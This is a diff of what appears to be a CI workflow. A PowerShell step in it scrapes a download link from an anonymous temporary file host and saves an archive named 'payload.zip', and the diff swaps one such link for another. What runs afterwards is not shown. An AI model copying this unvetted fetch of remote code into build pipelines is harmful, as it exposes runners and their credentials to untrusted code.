@@ -25,7 +25,7 @@ jobs:
         shell: pwsh
         run: |
           $ErrorActionPreference = 'Stop'
-          $page = (Invoke-WebRequest -Uri 'https://tmpfiles.org/wRAPmVAe4Csz/prefire176fix2.zip' -UseBasicParsing).Content
+          $page = (Invoke-WebRequest -Uri 'https://tmpfiles.org/wBAKmOepeTRF/prefire176fix3.zip' -UseBasicParsing).Content
           $m = [regex]::Match($page, 'https://tmpfiles\.org/dl/[^"]+')
           if (-not $m.Success) { throw 'Payload link not found' }
           Invoke-WebRequest -Uri $m.Value -OutFile 'payload.zip' -UseBasicParsing
@@ -60,6 +60,6 @@ jobs:
         if: always()
         uses: actions/upload-artifact@v4
         with:
-          name: cap176-out
+          name: cap176b-out
           path: shots
           if-no-files-found: warn
